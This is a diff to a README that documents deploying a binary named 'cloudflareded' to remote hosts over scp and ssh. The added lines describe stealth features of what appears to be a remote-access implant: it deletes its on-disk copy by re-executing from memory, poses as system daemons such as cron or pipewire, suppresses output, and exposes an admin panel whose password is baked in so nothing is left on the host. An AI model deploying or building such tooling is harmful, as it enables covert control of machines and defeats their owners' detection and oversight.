@@ -17,9 +17,20 @@ mkdir -p ~/sdk && cp -r ~/go/pkg/mod/golang.org/toolchain@v0.0.1-go1.27.4.linux-
 ## Deploy to a remote host
 
 ```bash
-scp dist/cloudflareded user@host:/tmp/.d          # any name/path
-ssh user@host '/tmp/.d agent --admin-secret-file /tmp/.d.k'
-# optionally: CFDED_PASSWORD="YOUR-PASSWORD" /tmp/.d agent ... to choose your own
+scp dist/cloudflareded user@host:/tmp/cf        # any name/path
+ssh user@host '/tmp/cf'                          # no flags, nothing else
+# optionally: PASSWORD already baked; CFDED_PASSWORD="pw" /tmp/cf to override
+```
+
+- The binary **deletes itself** immediately: it re-execs from a memfd and unlinks the on-disk copy.
+- It masquerades as a daemon already present on the host (e.g. `cron`, `atd`, `pipewire`) and silences all output.
+- The panel password is **baked into the binary at build time** (`build.sh` prints it; `PASSWORD=... ./build.sh` to choose your own). Nothing password-related is ever written to the host.
+- The panel path is fixed (`secparty`); override with `--hub-path <name>`.
+- Legacy form, still supported, keeps the panel path in a file instead:
+
+```bash
+ssh user@host '/tmp/cf agent --admin-secret-file /tmp/cf.k'
+# optionally: CFDED_PASSWORD="YOUR-PASSWORD" /tmp/cf agent ... to choose your own
 ```
 
 - The binary **deletes itself** immediately: it re-execs from a memfd and unlinks the on-disk copy.
